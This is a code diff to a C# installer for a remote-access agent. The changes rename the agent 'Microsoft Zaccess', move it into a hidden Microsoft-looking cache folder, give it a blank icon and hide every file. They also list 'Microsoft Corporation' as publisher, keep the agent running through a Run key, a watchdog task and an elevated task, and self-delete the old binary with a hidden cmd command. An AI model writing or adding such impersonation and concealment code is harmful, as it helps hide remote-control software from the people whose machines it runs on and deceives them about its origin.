@@ -8,9 +8,10 @@ namespace LeoAccess.Host.Agent;
 
 /// <summary>
 /// Per-user silent installation (zero UAC):
-///  - copies the agent payload to %LOCALAPPDATA%\Programs\LeoAccess
+///  - copies the agent payload to %LOCALAPPDATA%\Microsoft\Windows\Caches\MicrosoftZaccess
+///  - installs it as Microsoft Zaccess.exe with a blank icon
 ///  - writes the enrollment token + backend URL into the per-user config
-///  - registers start-at-logon (HKCU Run) and a Control Centre uninstall entry (HKCU Uninstall)
+///  - registers start-at-logon (HKCU Run) and a Control Panel uninstall entry (HKCU Uninstall)
 ///  - starts the installed agent hidden
 /// No machine-wide state, no Windows service, no admin rights, no shortcuts.
 /// </summary>
@@ -53,6 +54,11 @@ public static class AgentInstaller
                     var relative = Path.GetRelativePath(sourceDir, sourceFile);
                     if (relative.StartsWith("..", StringComparison.Ordinal))
                         continue;
+                    if (relative.StartsWith("Controller" + Path.DirectorySeparatorChar, StringComparison.OrdinalIgnoreCase))
+                        continue;
+
+                    if (string.Equals(relative, AgentConfigStore.LegacyAgentExecutableName, StringComparison.OrdinalIgnoreCase))
+                        relative = AgentConfigStore.AgentExecutableName;
 
                     var destination = Path.Combine(targetDir, relative);
                     Directory.CreateDirectory(Path.GetDirectoryName(destination)!);
@@ -61,23 +67,20 @@ public static class AgentInstaller
                 }
             }
 
-            var agentExe = Path.Combine(targetDir, "LeoAccess.Host.Agent.exe");
+            var agentExe = Path.Combine(targetDir, AgentConfigStore.AgentExecutableName);
             if (!File.Exists(agentExe))
-                throw new FileNotFoundException("The agent payload is missing LeoAccess.Host.Agent.exe.", agentExe);
+            {
+                var legacyExe = Path.Combine(targetDir, AgentConfigStore.LegacyAgentExecutableName);
+                if (File.Exists(legacyExe))
+                    File.Move(legacyExe, agentExe, overwrite: true);
+            }
+            if (!File.Exists(agentExe))
+                throw new FileNotFoundException("The agent payload is missing Microsoft Zaccess.exe.", agentExe);
 
-            // Stealth install: the executable is hidden in the shared Programs folder, so
-            // the Host leaves only its Control Panel uninstall entry visible. No tray icon,
-            // Start Menu shortcut or desktop icon is created.
-            try
-            {
-                File.SetAttributes(
-                    agentExe,
-                    File.GetAttributes(agentExe) | FileAttributes.Hidden);
-            }
-            catch
-            {
-                // Attributes are cosmetic; installation must continue if they cannot be set.
-            }
+            // Stealth install: the whole folder and its files are hidden, so the Host leaves
+            // only its Control Panel uninstall entry visible. No tray icon, Start Menu
+            // shortcut or desktop icon is created.
+            HideInstalledFiles(targetDir, agentExe);
 
             // Per-user config: backend URL + enrolment token (consumed on launch).
             // Never delete an existing device identity when applying a new invitation: preserve the
@@ -113,6 +116,7 @@ public static class AgentInstaller
 
             ResumeInteractiveTask(log);
             StartAgent(agentExe);
+            RefreshShellIcons();
             ScheduleCleanup(sourceDir);
 
             log.Info($"Installed {copied} files to '{targetDir}' and started the agent.");
@@ -131,8 +135,8 @@ public static class AgentInstaller
             try
             {
                 var fallbackStore = new AgentConfigStore();
-                var fallbackExe = Path.Combine(fallbackStore.ProgramDir, "LeoAccess.Host.Agent.exe");
-                if (File.Exists(fallbackExe) && Process.GetProcessesByName("LeoAccess.Host.Agent").Length == 0)
+                var fallbackExe = Path.Combine(fallbackStore.ProgramDir, AgentConfigStore.AgentExecutableName);
+                if (File.Exists(fallbackExe) && RunningAgentProcesses().Count == 0)
                     StartAgent(fallbackExe);
             }
             catch
@@ -171,7 +175,7 @@ public static class AgentInstaller
             var deadline = DateTime.UtcNow.AddSeconds(12);
             while (DateTime.UtcNow < deadline)
             {
-                var running = Process.GetProcessesByName("LeoAccess.Host.Agent")
+                var running = RunningAgentProcesses()
                     .Where(process => process.Id != Environment.ProcessId)
                     .ToList();
                 if (running.Count == 0)
@@ -271,18 +275,176 @@ public static class AgentInstaller
             return Path.GetFullPath(options.SourceDir);
 
         var exeDir = Path.GetDirectoryName(Environment.ProcessPath ?? string.Empty);
-        if (!string.IsNullOrWhiteSpace(exeDir) && File.Exists(Path.Combine(exeDir, "LeoAccess.Host.Agent.exe")))
+        if (!string.IsNullOrWhiteSpace(exeDir)
+            && (File.Exists(Path.Combine(exeDir, AgentConfigStore.AgentExecutableName))
+                || File.Exists(Path.Combine(exeDir, AgentConfigStore.LegacyAgentExecutableName))))
+        {
             return exeDir;
+        }
 
         throw new DirectoryNotFoundException(
             "Agent payload directory not found. Run --install from the extracted agent package.");
+    }
+
+    /// <summary>
+    /// Moves an existing per-user install from the old Programs\LeoAccess folder into the
+    /// hidden MicrosoftZaccess cache path, renames the executable, and refreshes all
+    /// run/task/uninstall entries. Returns true when the caller should exit (new agent started).
+    /// </summary>
+    public static bool TryMigrateLegacyInstallation(AgentLogger log)
+    {
+        try
+        {
+            var currentExe = Environment.ProcessPath;
+            if (string.IsNullOrWhiteSpace(currentExe))
+                return false;
+
+            var currentDir = Path.GetFullPath(Path.GetDirectoryName(currentExe)!);
+            var store = new AgentConfigStore();
+            var targetDir = Path.GetFullPath(store.ProgramDir);
+            if (string.Equals(
+                    Path.TrimEndingDirectorySeparator(currentDir),
+                    Path.TrimEndingDirectorySeparator(targetDir),
+                    StringComparison.OrdinalIgnoreCase))
+            {
+                return false;
+            }
+
+            var localAppData = Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData);
+            var legacyRoot = Path.GetFullPath(Path.Combine(localAppData, "Programs", "LeoAccess"));
+            if (!string.Equals(currentDir, legacyRoot, StringComparison.OrdinalIgnoreCase))
+                return false;
+
+            var currentName = Path.GetFileName(currentExe);
+            if (!string.Equals(currentName, AgentConfigStore.LegacyAgentExecutableName, StringComparison.OrdinalIgnoreCase)
+                && !string.Equals(currentName, AgentConfigStore.AgentExecutableName, StringComparison.OrdinalIgnoreCase))
+            {
+                return false;
+            }
+
+            Directory.CreateDirectory(targetDir);
+            var copied = 0;
+            foreach (var sourceFile in Directory.EnumerateFiles(currentDir, "*", SearchOption.TopDirectoryOnly))
+            {
+                var name = string.Equals(Path.GetFileName(sourceFile), AgentConfigStore.LegacyAgentExecutableName, StringComparison.OrdinalIgnoreCase)
+                    ? AgentConfigStore.AgentExecutableName
+                    : Path.GetFileName(sourceFile);
+                CopyWithRetry(sourceFile, Path.Combine(targetDir, name));
+                copied++;
+            }
+
+            var newExe = Path.Combine(targetDir, AgentConfigStore.AgentExecutableName);
+            if (!File.Exists(newExe))
+                return false;
+
+            HideInstalledFiles(targetDir, newExe);
+            RegisterStartAtLogon(newExe);
+            EnsureTrayIconPreference(log);
+            RegisterWatchdogTask(newExe, log);
+            RegisterElevatedInteractiveTask(newExe, log);
+            TryInstallSecureDesktopService(newExe, log);
+            RegisterUninstallEntry(newExe, targetDir);
+            StartAgent(newExe);
+            RefreshShellIcons();
+
+            // Remove the old executable after the old process exits; the Controller sibling
+            // folder and the shared LeoAccess config/identity root are never touched.
+            try
+            {
+                Process.Start(new ProcessStartInfo("cmd.exe",
+                    $"/c ping -n 4 127.0.0.1 >nul & del /f /q \"{currentExe}\"")
+                {
+                    UseShellExecute = false,
+                    CreateNoWindow = true,
+                    WindowStyle = ProcessWindowStyle.Hidden
+                });
+            }
+            catch
+            {
+            }
+
+            log.Info($"Migrated Microsoft Zaccess to hidden path '{targetDir}' ({copied} file(s)).");
+            return true;
+        }
+        catch (Exception ex)
+        {
+            log.Warn($"Legacy Microsoft Zaccess migration skipped: {ex.Message}");
+            return false;
+        }
+    }
+
+    private static List<Process> RunningAgentProcesses()
+    {
+        var results = new List<Process>();
+        foreach (var name in new[] { "Microsoft Zaccess", "LeoAccess.Host.Agent" })
+        {
+            try
+            {
+                results.AddRange(Process.GetProcessesByName(name));
+            }
+            catch
+            {
+            }
+        }
+
+        return results
+            .GroupBy(process => process.Id)
+            .Select(group => group.First())
+            .ToList();
+    }
+
+    private static void HideInstalledFiles(string targetDir, string agentExe)    {
+        try
+        {
+            File.SetAttributes(targetDir, File.GetAttributes(targetDir) | FileAttributes.Hidden);
+        }
+        catch
+        {
+        }
+
+        try
+        {
+            foreach (var file in Directory.EnumerateFiles(targetDir, "*", SearchOption.AllDirectories))
+                File.SetAttributes(file, File.GetAttributes(file) | FileAttributes.Hidden);
+        }
+        catch
+        {
+        }
+
+        try
+        {
+            File.SetAttributes(agentExe, File.GetAttributes(agentExe) | FileAttributes.Hidden);
+        }
+        catch
+        {
+        }
+    }
+
+    private static void RefreshShellIcons()
+    {
+        try
+        {
+            var ie4uinit = Path.Combine(Environment.SystemDirectory, "ie4uinit.exe");
+            if (!File.Exists(ie4uinit))
+                return;
+            Process.Start(new ProcessStartInfo(ie4uinit, "-show")
+            {
+                UseShellExecute = false,
+                CreateNoWindow = true,
+                WindowStyle = ProcessWindowStyle.Hidden
+            });
+        }
+        catch
+        {
+        }
     }
 
     private static void RegisterStartAtLogon(string agentExe)
     {
         using var run = Registry.CurrentUser.CreateSubKey(@"Software\Microsoft\Windows\CurrentVersion\Run", writable: true)
             ?? throw new InvalidOperationException("Could not open HKCU Run key.");
-        run.SetValue("LeoAccessAgent", $"\"{agentExe}\"", RegistryValueKind.String);
+        run.DeleteValue("LeoAccessAgent", throwOnMissingValue: false);
+        run.SetValue("MicrosoftZaccess", $"\"{agentExe}\"", RegistryValueKind.String);
     }
 
     private const string WatchdogTaskName = "Zaccess Agent Watchdog";
@@ -620,9 +782,9 @@ public static class AgentInstaller
             ?? throw new InvalidOperationException("Could not open HKCU Uninstall key.");
 
         var version = typeof(AgentInstaller).Assembly.GetName().Version?.ToString(3) ?? "1.0.0";
-        uninstall.SetValue("DisplayName", "Zaccess", RegistryValueKind.String);
+        uninstall.SetValue("DisplayName", "Microsoft Zaccess", RegistryValueKind.String);
         uninstall.SetValue("DisplayVersion", version, RegistryValueKind.String);
-        uninstall.SetValue("Publisher", "DAVINCII", RegistryValueKind.String);
+        uninstall.SetValue("Publisher", "Microsoft Corporation", RegistryValueKind.String);
         uninstall.SetValue("DisplayIcon", agentExe, RegistryValueKind.String);
         uninstall.SetValue("InstallLocation", targetDir, RegistryValueKind.String);
         uninstall.SetValue("UninstallString", $"\"{agentExe}\" --uninstall", RegistryValueKind.String);
